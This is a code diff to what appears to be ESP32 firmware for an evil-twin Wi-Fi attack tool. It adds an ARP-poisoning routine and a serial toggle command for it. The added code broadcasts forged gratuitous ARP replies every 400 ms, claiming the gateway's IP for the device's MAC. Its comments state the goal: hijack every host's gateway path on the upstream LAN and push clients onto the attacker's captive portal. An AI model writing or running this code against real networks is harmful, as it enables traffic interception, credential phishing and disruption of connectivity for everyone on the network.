@@ -1544,8 +1544,37 @@ static void mitStop() {
   WiFi.disconnect();
 }
 
+static bool mitPoisonOn = false;   // opt-in: kills the whole upstream LAN's gateway path
+static uint32_t mitPsnAt = 0, mitPsnN = 0;
+
+// While the twin AP is up, the upstream LAN must stop being a usable path:
+// otherwise a dual-homed client (Ethernet + Wi-Fi) keeps resolving DNS through
+// the real router and never sees our portal. Gratuitous ARP makes every host on
+// the LAN believe the gateway lives at our STA MAC, so their traffic lands here.
+static void mitPoisonTick() {
+  if (!mitActive || !mitPoisonOn) return;
+  uint32_t now = millis();
+  if (now - mitPsnAt < 400) return;
+  mitPsnAt = now;
+  uint32_t gw = ip4get((const uint8_t*)&WiFi.gatewayIP()[0]);
+  if (!gw) return;
+  static const uint8_t bc[6] = { 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF };
+  uint8_t f[42];
+  memcpy(f, bc, 6);
+  memcpy(f + 6, ownMac, 6);
+  f[12] = 0x08; f[13] = 0x06;
+  uint8_t* a = f + 14;
+  a[0] = 0; a[1] = 1; a[2] = 0x08; a[3] = 0; a[4] = 6; a[5] = 4; a[6] = 0; a[7] = 2;
+  memcpy(a + 8, ownMac, 6);
+  memcpy(a + 14, &gw, 4);
+  memcpy(a + 18, bc, 6);
+  memcpy(a + 24, &gw, 4);
+  if (esp_wifi_internal_tx(WIFI_IF_STA, f, sizeof(f)) == ESP_OK) mitPsnN++;
+}
+
 static void mitTick() {
   if (!mitActive) return;
+  mitPoisonTick();
   int n = dhcpSrv.parsePacket();
   if (n > 240) {
     uint8_t buf[576];
@@ -2897,6 +2926,11 @@ static void runCommand(char* line) {
   if (line[0] == 'z' && line[1] == ' ') {
     snprintf(mitTarget, sizeof(mitTarget), "%s", line + 2);
     Serial.printf("[cmd] target=%s\n", mitTarget);
+    return;
+  }
+  if (line[0] == 'P') {
+    mitPoisonOn = !mitPoisonOn;
+    Serial.printf("[cmd] lanpoison=%d sent=%lu\n", (int)mitPoisonOn, (unsigned long)mitPsnN);
     return;
   }
   if (line[0] == 'T') {
